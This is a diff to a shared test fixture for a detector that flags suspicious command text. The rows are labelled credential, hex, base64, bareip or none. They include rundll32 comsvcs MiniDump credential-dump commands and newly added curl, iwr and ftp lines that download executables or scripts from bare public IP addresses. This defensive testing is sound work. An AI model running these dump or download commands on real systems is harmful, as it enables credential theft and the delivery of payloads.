@@ -1,6 +1,6 @@
 # text	expect	editions	note
 # Shared by tests/Test-TextIndicator.ps1 and tests/test-text-indicator.sh.
-# expect: credential | hex | base64 | none. editions: both | windows (the Linux
+# expect: credential | hex | base64 | bareip | none. editions: both | windows (the Linux
 # edition does not look for Windows credential dumps).
 rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\Temp\x.dmp full	credential	windows	comsvcs MiniDump by name
 rundll32 comsvcs.dll #24 640 c:\users\public\a.bin full	credential	windows	comsvcs MiniDump by ordinal
@@ -21,3 +21,16 @@ AYYqaHR0cHM6Ly9ybC1jYS1zZXJ2ZXIucmVkaXNsYWJz	none	both	inside a longer base64 ru
 0x00deadbeef687474703a2f2f6578616d706c65	none	both	inside a longer hex run (a dump): data
 u = "aHR0cHM6Ly9leGFtcGxlLnRlc3Q="	base64	both	after a quote
 url=687474703a2f2f6578616d706c652e74657374	hex	both	after an equals sign
+curl -o a.exe http://9.9.9.9/a.exe	bareip	both	download from a bare public IP
+iwr http://8.8.4.4:9000/p.ps1 -OutFile p.ps1	bareip	both	bare public IP with a port
+HTTP://1.1.1.1/A.EXE	bareip	both	scheme in upper case
+ftp://8.8.8.8/drop.bin	bareip	both	ftp scheme
+curl http://[2606:4700:4700::1111]/x	bareip	both	bracketed public IPv6
+wget http://192.168.1.10/tool.sh	none	both	private address: everyday admin work
+curl http://10.0.0.5:8080/health	none	both	private address with a port
+curl http://203.0.113.7/x	none	both	documentation range is not public
+curl http://127.0.0.1:5000/	none	both	loopback
+curl http://[::1]:8080/	none	both	IPv6 loopback
+curl http://1.1.1.1.example.test/a	none	both	a host name that starts with digits is not an IP
+sftp://9.9.9.9/x	none	both	only http, https and ftp URLs count
+tool --version 1.2.3.4	none	both	an address-shaped version, no URL
